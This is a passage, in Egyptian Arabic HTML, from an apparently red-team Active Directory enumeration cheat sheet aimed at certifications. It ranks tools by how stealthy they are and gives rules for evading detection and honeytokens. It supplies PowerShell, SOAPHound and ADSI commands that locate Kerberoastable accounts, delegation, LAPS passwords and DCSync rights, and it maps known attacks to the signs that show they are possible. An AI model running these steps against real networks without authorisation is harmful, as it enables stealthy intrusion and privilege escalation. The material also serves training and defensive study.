+<h3 id="AD-Enumeration-Cheatsheet-s71">أنهي أداة أهدى؟ <a class="anchor" href="#AD-Enumeration-Cheatsheet-s71" aria-label="لينك القسم ده">#</a></h3>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>الأداة</th>
+<th>البروتوكول</th>
+<th>على الديسك؟</th>
+<th>Script Block Logging</th>
+<th>الاكتشاف</th>
+</tr>
+</thead><tbody><tr>
+<td>PowerView</td>
+<td>LDAP 389</td>
+<td>✅ / في الذاكرة</td>
+<td>✅ بيتسجل + AMSI بيعرفه</td>
+<td><span class="sig high" role="img" aria-label="صاخب"></span></td>
+</tr>
+<tr>
+<td>SharpView / SharpHound</td>
+<td>LDAP + SMB</td>
+<td>✅</td>
+<td>❌</td>
+<td><span class="sig high" role="img" aria-label="صاخب"></span> signatures معروفة</td>
+</tr>
+<tr>
+<td><code>net.exe</code></td>
+<td>SAMR (RPC)</td>
+<td>—</td>
+<td>❌</td>
+<td><span class="sig med" role="img" aria-label="متوسط"></span> MDI بيكشف SAMR recon</td>
+</tr>
+<tr>
+<td><strong>AD Module</strong></td>
+<td><strong>ADWS 9389</strong></td>
+<td>DLL موقّعة</td>
+<td>✅ بس الأوامر شكلها إدارة عادية</td>
+<td><span class="sig low" role="img" aria-label="هادي"></span></td>
+</tr>
+<tr>
+<td><strong>SOAPHound</strong></td>
+<td><strong>ADWS 9389</strong></td>
+<td>✅</td>
+<td>❌</td>
+<td><span class="sig low" role="img" aria-label="هادي"></span> / <span class="sig med" role="img" aria-label="متوسط"></span></td>
+</tr>
+<tr>
+<td><code>[adsisearcher]</code> (.NET built-in)</td>
+<td>LDAP 389</td>
+<td>❌ مفيش أداة خالص</td>
+<td>✅</td>
+<td><span class="sig low" role="img" aria-label="هادي"></span> / <span class="sig med" role="img" aria-label="متوسط"></span></td>
+</tr>
+</tbody></table></div>
+<p><strong>الخلاصة‏:‏</strong></p>
+<ul>
+<li>🥇 <strong>AD Module</strong> للشغل التفاعلي — موقّع من مايكروسوفت‏،‏ وترافيكه على <strong>ADWS</strong> نفس اللي بيستخدمه أدمن الدومين في <code>dsa.msc</code> و PowerShell‏.‏ الـ ADWS مشفّر وبيتحوّل لـ LDAP جوه الـ DC نفسه‏،‏ فأدوات زي MDI اللي بتعتمد على تحليل ترافيك LDAP على الشبكة بتشوف أقل‏.‏</li>
+<li>🥈 <strong>SOAPHound</strong> بدل SharpHound لما تحتاج داتا BloodHound — بيجمعها كلها بـ ADWS من غير ما يلمس ولا جهاز‏.‏</li>
+<li>🥉 <strong><code>[adsisearcher]</code></strong> لو مش قادر تحمّل أي حاجة — جزء من .NET نفسه‏،‏ مفيش ملف ولا import‏.‏</li>
+</ul>
+<h3 id="AD-Enumeration-Cheatsheet-s72">قواعد OPSEC عامة (طبّقها على أي أمر) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s72" aria-label="لينك القسم ده">#</a></h3>
+<ol>
+<li><strong>حدد الـ attributes‏:‏</strong> متستخدمش <code>-Properties *</code> — اطلب اللي محتاجه بس (<code>-Properties description,adminCount</code>)‏.‏</li>
+<li><strong>حدد الـ filter‏:‏</strong> <code>-LDAPFilter</code> محدد أحسن من <code>-Filter *</code> وبعدين تفلتر في PowerShell‏.‏</li>
+<li><strong>نفس الـ DC‏:‏</strong> استخدم <code>-Server &lt;DC&gt;</code> ثابت عشان الترافيك ميتوزعش بشكل غريب‏.‏</li>
+<li><strong>ابعد عن الـ Honeytokens‏:‏</strong> قبل ما تلمس يوزر‏،‏ بص على <code>logonCount</code> و <code>lastLogonTimestamp</code> و <code>pwdLastSet</code> — حساب &quot;أدمن&quot; عمره ما عمل login = فخ‏.‏</li>
+<li><strong>ابعد عن <code>net user /domain</code> و <code>net group /domain</code>‏:‏</strong> بيستخدموا <strong>SAMR</strong> واللي MDI بيكشفه‏.‏</li>
+<li><strong>متلمسش الأجهزة‏:‏</strong> كل حاجة ممكن تتعرف من LDAP أو SYSVOL اعرفها من هناك‏.‏ الـ scan على أجهزة (SMB / RPC / WMI) آخر حل وعلى أجهزة محددة بس‏.‏</li>
+<li><strong>وزّع الوقت‏:‏</strong> متعملش كل الـ enumeration في دقيقة واحدة‏.‏ استعلام كل شوية أطبع من 500 استعلام ورا بعض‏.‏</li>
+<li><strong>احفظ واشتغل offline‏:‏</strong> اسحب الداتا مرة واحدة واحفظها (<code>Export-Clixml</code>) واشتغل عليها من غير ما ترجع للـ DC‏.‏</li>
+</ol>
+<h3 id="AD-Enumeration-Cheatsheet-s73">AD Module – كل المعلومات بأهدى شكل <a class="anchor" href="#AD-Enumeration-Cheatsheet-s73" aria-label="لينك القسم ده">#</a></h3>
+<h4 id="AD-Enumeration-Cheatsheet-s74">التجهيز <a class="anchor" href="#AD-Enumeration-Cheatsheet-s74" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>Import-Module C:\AD\Tools\ADModule-master\Microsoft.ActiveDirectory.Management.dll
+Import-Module C:\AD\Tools\ADModule-master\ActiveDirectory\ActiveDirectory.psd1
+$DC  = (Get-ADDomainController -Discover).HostName[0]  <span class="c"> # <bdi dir="rtl">DC واحد ثابت</bdi></span>
+$DN  = (Get-ADDomain -Server $DC).DistinguishedName
+New-Item -ItemType Directory -Force .\loot | Out-Null</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> بيستورد الموديول‏،‏ يختار DC واحد تستخدمه في كل الأوامر‏،‏ ويحفظ الـ DN بتاع الدومين ويعمل فولدر تحفظ فيه النتائج‏.‏</p>
+<h4 id="AD-Enumeration-Cheatsheet-s75">Domain + Policy + DCs <a class="anchor" href="#AD-Enumeration-Cheatsheet-s75" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>Get-ADDomain -Server $DC | select DNSRoot,DomainSID,PDCEmulator,ParentDomain,ChildDomains
+Get-ADDefaultDomainPasswordPolicy -Server $DC | select MinPasswordLength,LockoutThreshold,LockoutObservationWindow
+Get-ADDomainController -Filter * -Server $DC | select HostName,IPv4Address,OperatingSystem</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> كل معلومات الدومين والـ SID والـ password policy والـ DCs في 3 استعلامات صغيرين‏.‏</p>
+<h4 id="AD-Enumeration-Cheatsheet-s76">Users (مرة واحدة بالـ attributes المهمة بس) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s76" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>$users = Get-ADUser -Filter * -Server $DC -Properties description,adminCount,memberOf,servicePrincipalName,userAccountControl,sidHistory,logonCount,lastLogonTimestamp,pwdLastSet
+$users | Export-Clixml .\loot\users.xml</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> استعلام <strong>واحد</strong> بيجيب كل اللي محتاجه عن اليوزرز‏،‏ وبعد كده كل الفلترة بتحصل offline على الـ <code>$users</code> من غير ما تكلم الـ DC تاني‏:‏</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>$users | ?{$_.adminCount -eq 1} | select samaccountname                                 <span class="c"> # <bdi dir="rtl">المميزين</bdi></span>
+$users | ?{$_.description} | select samaccountname,description                          <span class="c"> # <bdi dir="rtl">الـ Description</bdi></span>
+$users | ?{$_.sidHistory} | select samaccountname,sidHistory                            <span class="c"> # <bdi dir="ltr">SID History</bdi></span>
+$users | ?{$_.servicePrincipalName} | select samaccountname,servicePrincipalName        <span class="c"> # <bdi dir="ltr">Kerberoastable</bdi></span>
+$users | ?{$_.userAccountControl -band 4194304} | select samaccountname                 <span class="c"> # <bdi dir="rtl">من غير Pre-Auth (ASREPRoast)</bdi></span>
+$users | ?{$_.userAccountControl -band 524288} | select samaccountname                  <span class="c"> # <bdi dir="ltr">Unconstrained Delegation</bdi></span>
+$users | ?{$_.adminCount -eq 1 -and $_.logonCount -eq 0} | select samaccountname        <span class="c"> # <bdi dir="rtl">⚠️ غالبًا Honeytoken</bdi></span></code></pre></div>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span> / <span class="sig med" role="img" aria-label="متوسط"></span> استعلام واحد مكان عشرات‏.‏ لو الدومين كبير جدًا قسّمه بـ <code>-SearchBase</code> على الـ OUs‏.‏</p>
+<h4 id="AD-Enumeration-Cheatsheet-s77">Computers <a class="anchor" href="#AD-Enumeration-Cheatsheet-s77" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>$computers = Get-ADComputer -Filter * -Server $DC -Properties dNSHostName,operatingSystem,userAccountControl,msDS-AllowedToDelegateTo,msDS-AllowedToActOnBehalfOfOtherIdentity,ms-Mcs-AdmPwd,lastLogonTimestamp
+$computers | Export-Clixml .\loot\computers.xml
+
+$computers | select dNSHostName,operatingSystem
+$computers | ?{$_.userAccountControl -band 524288} | select dNSHostName      <span class="c"> # <bdi dir="rtl">Unconstrained Delegation (غير الـ DCs)</bdi></span>
+$computers | ?{$_.'msDS-AllowedToDelegateTo'} | select dNSHostName,msDS-AllowedToDelegateTo  <span class="c"> # <bdi dir="ltr">Constrained Delegation</bdi></span>
+$computers | ?{$_.'ms-Mcs-AdmPwd'} | select dNSHostName,ms-Mcs-AdmPwd        <span class="c"> # <bdi dir="rtl">LAPS اللي تقدر تقراه</bdi></span></code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> كل الأجهزة + الـ delegation + LAPS في استعلام واحد‏،‏ والفلترة offline‏.‏ ⚠️ لو مش عايز تلمس <code>ms-Mcs-AdmPwd</code> (ممكن يكون عليه auditing) شيله من الـ Properties‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span> (من غير <code>-Ping</code> — متلمسش الأجهزة)</p>
+<h4 id="AD-Enumeration-Cheatsheet-s78">Groups + Members <a class="anchor" href="#AD-Enumeration-Cheatsheet-s78" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>$groups = Get-ADGroup -Filter * -Server $DC -Properties member,adminCount
+$groups | Export-Clixml .\loot\groups.xml
+
+Get-ADGroupMember -Identity 'Domain Admins' -Recursive -Server $DC | select samaccountname
+Get-ADPrincipalGroupMembership -Identity $env:USERNAME -Server $DC | select name</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> كل الجروبات بأعضائها (خاصية <code>member</code>) مرة واحدة‏.‏ أعضاء أي جروب بعد كده ممكن تعرفهم offline من <code>$groups</code>‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span> قراءة خاصية <code>member</code> بـ LDAP/ADWS أهدى بكتير من <code>net group /domain</code> (SAMR)‏.‏</p>
+<h4 id="AD-Enumeration-Cheatsheet-s79">OUs + GPOs + Restricted Groups (من غير ما تلمس أجهزة) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s79" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>Get-ADOrganizationalUnit -Filter * -Server $DC -Properties gPLink | select Name,DistinguishedName,gPLink | Export-Clixml .\loot\ous.xml
+$gpos = Get-ADObject -SearchBase &quot;CN=Policies,CN=System,$DN&quot; -Filter 'objectClass -eq &quot;groupPolicyContainer&quot;' -Server $DC -Properties displayName,gPCFileSysPath
+$gpos | select displayName,Name,gPCFileSysPath
+
+<span class="c"># <bdi dir="rtl">Local Admins عن طريق GPO = Restricted Groups و Group Policy Preferences</bdi></span>
+$gpos | %{
+  $p = $_.gPCFileSysPath
+  Get-Content &quot;$p\Machine\Microsoft\Windows NT\SecEdit\GptTmpl.inf&quot; -ErrorAction SilentlyContinue | Select-String 'Group Membership' -Context 0,10
+  Get-Content &quot;$p\Machine\Preferences\Groups\Groups.xml&quot; -ErrorAction SilentlyContinue
+}</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> بدل <code>Find-LocalAdminAccess</code> اللي بيلف على كل الأجهزة‏،‏ بتقرا ملفات الـ GPO من <strong>SYSVOL</strong> على الـ DC وتعرف مين بيتضاف لـ Administrators على أنهي OU — وتربطها بالأجهزة اللي جوه الـ OU ده‏.‏ كده بتعرف الـ Local Admins <strong>من غير ما تلمس ولا جهاز</strong>‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span> قراءة SYSVOL ترافيك طبيعي جدًا (كل جهاز في الدومين بيعمله)‏.‏</p>
+<h4 id="AD-Enumeration-Cheatsheet-s80">ACLs – على الـ objects المهمة بس <a class="anchor" href="#AD-Enumeration-Cheatsheet-s80" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>$targets = @(
+  $DN,                                                    <span class="c"> # <bdi dir="rtl">الدومين نفسه (DCSync)</bdi></span>
+  &quot;CN=AdminSDHolder,CN=System,$DN&quot;,                       <span class="c"> # <bdi dir="rtl">بيتنسخ على كل الحسابات المميزة</bdi></span>
+  (Get-ADGroup 'Domain Admins' -Server $DC).DistinguishedName
+) + ($gpos.DistinguishedName)                             <span class="c"> # <bdi dir="rtl">الـ GPOs</bdi></span>
+
+$targets | %{
+  $dn = $_
+  (Get-Acl &quot;AD:\$dn&quot;).Access |
+    ?{ $_.ActiveDirectoryRights -match 'GenericAll|GenericWrite|WriteDacl|WriteOwner|ExtendedRight|WriteProperty' -and
+       $_.IdentityReference -notmatch 'Domain Admins|Enterprise Admins|SYSTEM|Administrators|Domain Controllers' } |
+    select @{n='Object';e={$dn}},IdentityReference,ActiveDirectoryRights,ObjectType
+} | Export-Clixml .\loot\acls.xml</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> بدل ما تقرا ACL <strong>كل</strong> objects الدومين (<code>Invoke-ACLScanner</code>)‏،‏ بتقرا بس الـ ACLs اللي بتوصّلك لـ Domain Admin‏:‏ الدومين (DCSync)‏،‏ <code>AdminSDHolder</code> (اللي بيتطبق على كل الحسابات المحمية)‏،‏ جروب Domain Admins‏،‏ والـ GPOs‏.‏ والفلتر بيشيل الصلاحيات الطبيعية بتاعة الأدمنز عشان يفضل المثير للاهتمام بس‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span> عشرات الـ objects بدل عشرات الآلاف‏.‏</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">DCSync – GUIDs الصلاحيتين</bdi></span>
+(Get-Acl &quot;AD:\$DN&quot;).Access | ?{ $_.ObjectType -in '1131f6aa-9c07-11d1-f79f-00c04fc2dcd2','1131f6ad-9c07-11d1-f79f-00c04fc2dcd2' } | select IdentityReference,ObjectType</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> مين يقدر يعمل DCSync‏.‏</p>
+<h4 id="AD-Enumeration-Cheatsheet-s81">Trusts + Forest <a class="anchor" href="#AD-Enumeration-Cheatsheet-s81" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>Get-ADForest -Server $DC | select Name,RootDomain,Domains,GlobalCatalogs
+Get-ADTrust -Filter * -Server $DC | select Source,Target,Direction,IntraForest,ForestTransitive,SIDFilteringForestAware,FilteringQuarantined,TGTDelegation</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> الـ Forest والـ trusts كلها في استعلامين‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span></p>
+<h4 id="AD-Enumeration-Cheatsheet-s82">Sessions و Local Admin (الحاجة الوحيدة اللي محتاجة تلمس أجهزة) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s82" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">1) اعرف المرشحين offline الأول (Restricted Groups فوق + أجهزة Unconstrained Delegation + السيرفرات المهمة)</bdi></span>
+<span class="c"># <bdi dir="rtl">2) اكتبهم في ملف صغير</bdi></span>
+<span class="c"># <bdi dir="rtl">3) اسأل عليهم هما بس</bdi></span>
+Invoke-SessionHunter -NoPortScan -RawResults -Targets C:\AD\Tools\servers.txt | select Hostname,UserSession,Access</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> الـ AD Module مبيعرفش sessions — دي معلومة موجودة على الأجهزة نفسها مش في AD‏.‏ عشان كده بتحدد الأجهزة المرشحة من الداتا اللي جمعتها‏،‏ وتسأل على 3-5 أجهزة بس بدل الدومين كله‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig med" role="img" aria-label="متوسط"></span> أجهزة قليلة ومحددة‏.‏</p>
+<h3 id="AD-Enumeration-Cheatsheet-s83">SOAPHound – داتا BloodHound عن طريق ADWS <a class="anchor" href="#AD-Enumeration-Cheatsheet-s83" aria-label="لينك القسم ده">#</a></h3>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/FalconForceTeam/SOAPHound"><svg aria-hidden="true"><use href="#i-git"/></svg>FalconForceTeam/SOAPHound</a></p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">1) Cache للـ SIDs والـ GUIDs</bdi></span>
+.\SOAPHound.exe --buildcache -c C:\Users\Public\cache.txt
+
+<span class="c"># <bdi dir="rtl">2) جمع داتا BloodHound (يوزرز، جروبات، أجهزة، ACLs، GPOs، OUs، trusts)</bdi></span>
+.\SOAPHound.exe -c C:\Users\Public\cache.txt --bhdump -o C:\Users\Public\out
+
+<span class="c"># <bdi dir="rtl">3) لو الدومين كبير – قسّم الاستعلامات</bdi></span>
+.\SOAPHound.exe -c C:\Users\Public\cache.txt --bhdump -o C:\Users\Public\out --autosplit --threshold 1000</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> بيجمع نفس داتا SharpHound بتاعة LDAP (كل اللي PowerView و AD Module بيجيبوه + الـ ACLs كلها) بس عن طريق <strong>ADWS</strong> بدل LDAP‏،‏ و<strong>من غير ما يلمس أي جهاز</strong> (مفيش sessions ولا local admin scan)‏.‏ بعدين ترفع الـ JSON على BloodHound وتشتغل offline‏.‏ <code>--autosplit</code> بيقسّم الاستعلام لأجزاء صغيرة عشان ميبانش استعلام ضخم واحد‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span> / <span class="sig med" role="img" aria-label="متوسط"></span> — مفيش LDAP ولا SMB‏.‏ بس الـ binary على الديسك فممكن Defender يمسكه بالـ signature‏.‏</p>
+<h3 id="AD-Enumeration-Cheatsheet-s84"><code>[adsisearcher]</code> – من غير أي أداة <a class="anchor" href="#AD-Enumeration-Cheatsheet-s84" aria-label="لينك القسم ده">#</a></h3>
+<blockquote>
+<p class="k k-tip">جزء من .NET نفسه‏:‏ مفيش ملف تنزّله ولا موديول تستورده‏.‏ استخدمه لما مش قادر تحمّل حاجة‏.‏</p>
+</blockquote>
+<h4 id="AD-Enumeration-Cheatsheet-s85">Template عام <a class="anchor" href="#AD-Enumeration-Cheatsheet-s85" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>function Search-LDAP ($Filter, [string[]]$Props) {
+  $s = [adsisearcher]$Filter
+  $s.PageSize = 500
+  if ($Props) { $s.PropertiesToLoad.AddRange($Props) }
+  $s.FindAll() | %{ $o=@{}; foreach($p in $_.Properties.PropertyNames){ $o[$p]=$_.Properties[$p] -join ';' }; [pscustomobject]$o }
+}</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> function صغيرة بتعمل أي استعلام LDAP وترجّع بس الـ attributes اللي طلبتها‏.‏ <code>PageSize</code> بيقسّم النتيجة لصفحات بدل استعلام واحد ضخم‏.‏</p>
+<h4 id="AD-Enumeration-Cheatsheet-s86">كل المعلومات بيها <a class="anchor" href="#AD-Enumeration-Cheatsheet-s86" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>[System.DirectoryServices.ActiveDirectory.Domain]::GetCurrentDomain()                        <span class="c"> # <bdi dir="rtl">الدومين + الـ DCs</bdi></span>
+[System.DirectoryServices.ActiveDirectory.Forest]::GetCurrentForest()                        <span class="c"> # <bdi dir="rtl">الـ Forest + الدومينات + الـ GCs</bdi></span>
+([System.DirectoryServices.ActiveDirectory.Domain]::GetCurrentDomain()).GetAllTrustRelationships()  <span class="c"> # <bdi dir="rtl">الـ trusts</bdi></span>
+
+Search-LDAP '(&amp;(objectCategory=user)(adminCount=1))' samaccountname                           <span class="c"> # <bdi dir="rtl">المميزين</bdi></span>
+Search-LDAP '(&amp;(objectCategory=user)(description=*))' samaccountname,description              <span class="c"> # <bdi dir="rtl">الـ Description</bdi></span>
+Search-LDAP '(&amp;(objectCategory=user)(servicePrincipalName=*))' samaccountname,serviceprincipalname  <span class="c"> # <bdi dir="ltr">Kerberoastable</bdi></span>
+Search-LDAP '(&amp;(objectCategory=user)(userAccountControl:1.2.840.113556.1.4.803:=4194304))' samaccountname  <span class="c"> # <bdi dir="ltr">ASREPRoast</bdi></span>
+Search-LDAP '(sidHistory=*)' samaccountname,sidhistory                                        <span class="c"> # <bdi dir="ltr">SID History</bdi></span>
+Search-LDAP '(objectCategory=computer)' dnshostname,operatingsystem                           <span class="c"> # <bdi dir="rtl">الأجهزة</bdi></span>
+Search-LDAP '(userAccountControl:1.2.840.113556.1.4.803:=524288)' samaccountname              <span class="c"> # <bdi dir="ltr">Unconstrained Delegation</bdi></span>
+Search-LDAP '(msDS-AllowedToDelegateTo=*)' samaccountname,msds-allowedtodelegateto            <span class="c"> # <bdi dir="ltr">Constrained Delegation</bdi></span>
+Search-LDAP '(&amp;(objectCategory=group)(cn=Domain Admins))' member                              <span class="c"> # <bdi dir="rtl">أعضاء Domain Admins</bdi></span>
+Search-LDAP '(objectCategory=organizationalUnit)' name,gplink                                 <span class="c"> # <bdi dir="rtl">الـ OUs</bdi></span>
+Search-LDAP '(objectClass=groupPolicyContainer)' displayname,name,gpcfilesyspath              <span class="c"> # <bdi dir="rtl">الـ GPOs</bdi></span>
+Search-LDAP '(objectClass=trustedDomain)' name,trustdirection,trustattributes                 <span class="c"> # <bdi dir="rtl">الـ TDOs</bdi></span></code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> نفس معلومات الأقسام اللي فوق كلها بـ LDAP filters محددة‏.‏ الرقم <code>1.2.840.113556.1.4.803</code> معناه &quot;bitwise AND&quot; على <code>userAccountControl</code> (عشان تفلتر على flag معيّن)‏.‏</p>
+<h4 id="AD-Enumeration-Cheatsheet-s87">ACL بالـ ADSI <a class="anchor" href="#AD-Enumeration-Cheatsheet-s87" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>$domainDN = ([adsi]'LDAP://RootDSE').defaultNamingContext
+([adsi]&quot;LDAP://$domainDN&quot;).ObjectSecurity.Access | ?{ $_.ObjectType -in '1131f6aa-9c07-11d1-f79f-00c04fc2dcd2','1131f6ad-9c07-11d1-f79f-00c04fc2dcd2' } | select IdentityReference,ObjectType  <span class="c"> # <bdi dir="ltr">DCSync</bdi></span>
+([adsi]&quot;LDAP://CN=AdminSDHolder,CN=System,$domainDN&quot;).ObjectSecurity.Access | select IdentityReference,ActiveDirectoryRights  <span class="c"> # <bdi dir="ltr">AdminSDHolder</bdi></span></code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> قراءة الـ ACL بتاع object بـ <code>DirectoryEntry</code> مباشرةً — نفس فكرة <code>Get-Acl &quot;AD:\...&quot;</code>‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span> / <span class="sig med" role="img" aria-label="متوسط"></span> — LDAP عادي ومفيش أداة‏،‏ بس لسه PowerShell فبيتسجل في Script Block Logging‏.‏</p>
+<h2 id="AD-Enumeration-Cheatsheet-s88"><span class="num">5‏.‏</span> خريطة إنومريشن كل هجوم (Attack-Specific Enumeration) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s88" aria-label="لينك القسم ده">#</a></h2>
+<p class="k k-note"><strong>الفكرة‏:‏</strong> الأقسام اللي فاتت كانت إنومريشن عام للدومين (يوزرز‏،‏ جروبات‏،‏ ACLs‏،‏ ...)‏.‏ القسم ده مختلف‏:‏ لكل <strong>هجوم معروف</strong> في CRTP/CRTE‏،‏ إيه بالظبط العلامة (attribute/صلاحية) اللي بتدلّ إنه ممكن‏،‏ والأمر اللي بتلاقي بيه الهدف بسرعة‏.‏ اللي اتشرح بالتفصيل فوق (ACLs‏،‏ DCSync‏،‏ LAPS‏،‏ GPO‏،‏ Trusts‏،‏ Hunting) هنا هيبقى بس مُشار له بسهم‏،‏ مش متكرر من الأول‏.‏</p>
+<h3 id="AD-Enumeration-Cheatsheet-s89">الجدول الشامل <a class="anchor" href="#AD-Enumeration-Cheatsheet-s89" aria-label="لينك القسم ده">#</a></h3>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>الهجوم</th>
+<th>الإشارة اللي بتدور عليها</th>
+<th>OPSEC</th>
+<th>فين التفاصيل</th>
+</tr>
+</thead><tbody><tr>
+<td><strong>Kerberoasting</strong></td>
+<td><code>servicePrincipalName</code> موجود على يوزر</td>
+<td><span class="sig med" role="img" aria-label="متوسط"></span></td>
+<td>تحت ⬇️</td>
+</tr>
+<tr>
+<td><strong>ASREPRoasting</strong></td>
+<td><code>userAccountControl</code> بت <code>DONT_REQ_PREAUTH</code> (4194304)</td>
+<td><span class="sig low" role="img" aria-label="هادي"></span>/<span class="sig med" role="img" aria-label="متوسط"></span></td>
+<td>تحت ⬇️</td>
+</tr>
+<tr>
+<td><strong>Unconstrained Delegation</strong></td>
+<td><code>userAccountControl</code> بت <code>TRUSTED_FOR_DELEGATION</code> (524288)</td>
+<td><span class="sig low" role="img" aria-label="هادي"></span></td>
+<td>تحت ⬇️</td>
+</tr>
+<tr>
+<td><strong>Constrained Delegation</strong></td>
+<td><code>msDS-AllowedToDelegateTo</code> مش فاضي</td>
+<td><span class="sig low" role="img" aria-label="هادي"></span></td>
+<td>تحت ⬇️</td>
+</tr>
+<tr>
+<td><strong>RBCD</strong></td>
+<td><code>GenericWrite/GenericAll</code> على computer + <code>MachineAccountQuota</code></td>
+<td><span class="sig low" role="img" aria-label="هادي"></span></td>
+<td>تحت ⬇️</td>
+</tr>
+<tr>
+<td><strong>ACL Abuse</strong> (GenericAll/WriteDacl/…)</td>
+<td>ACL خطيرة على user/group/computer</td>
+<td><span class="sig low" role="img" aria-label="هادي"></span>/<span class="sig med" role="img" aria-label="متوسط"></span></td>
+<td>⬆️ قسم 🔐 ACLs فوق</td>
+</tr>
+<tr>
+<td><strong>DCSync</strong></td>
+<td><code>DS-Replication-Get-Changes[-All]</code> على جذر الدومين</td>
+<td><span class="sig low" role="img" aria-label="هادي"></span></td>
+<td>⬆️ قسم DCSync فوق</td>
+</tr>
+<tr>
+<td><strong>LAPS Read</strong></td>
+<td><code>ExtendedRight</code> على <code>ms-Mcs-AdmPwd</code></td>
+<td><span class="sig low" role="img" aria-label="هادي"></span></td>
+<td>⬆️ قسم LAPS فوق</td>
+</tr>
+<tr>
+<td><strong>GPO Abuse / Restricted Groups</strong></td>
+<td>صلاحية تعديل GPO مربوط بهدف مهم</td>
+<td><span class="sig low" role="img" aria-label="هادي"></span></td>
+<td>⬆️ قسم GPO فوق</td>
+</tr>
+<tr>
+<td><strong>Shadow Credentials</strong></td>
+<td>نفس GenericWrite/GenericAll (فوق) + <code>msDS-KeyCredentialLink</code></td>
+<td><span class="sig med" role="img" aria-label="متوسط"></span></td>
+<td>تحت ⬇️</td>
+</tr>
+<tr>
+<td><strong>gMSA Password Read</strong></td>
+<td><code>PrincipalsAllowedToRetrieveManagedPassword</code> (<code>msDS-GroupMSAMembership</code>)</td>
+<td><span class="sig low" role="img" aria-label="هادي"></span></td>
+<td>تحت ⬇️</td>
+</tr>
+<tr>
+<td><strong>dMSA / BadSuccessor</strong></td>
+<td><code>CreateChild</code> لـ <code>msDS-DelegatedManagedServiceAccount</code> على أي OU</td>
+<td><span class="sig med" role="img" aria-label="متوسط"></span></td>
+<td>تحت ⬇️</td>
+</tr>
+<tr>
+<td><strong>GPP Passwords</strong> (cpassword)</td>
+<td>ملفات XML قديمة في SYSVOL</td>
+<td><span class="sig low" role="img" aria-label="هادي"></span></td>
+<td>تحت ⬇️</td>
+</tr>
+<tr>
+<td><strong>AdminSDHolder Backdoor</strong></td>
+<td>ACL غريبة على <code>CN=AdminSDHolder,CN=System</code></td>
+<td><span class="sig low" role="img" aria-label="هادي"></span></td>
+<td>تحت ⬇️</td>
+</tr>
+<tr>
+<td><strong>ADCS Misconfig</strong> (ESC1…)</td>
+<td>قالب فيه <code>ENROLLEE_SUPPLIES_SUBJECT</code> + Enroll لليوزرز العاديين</td>
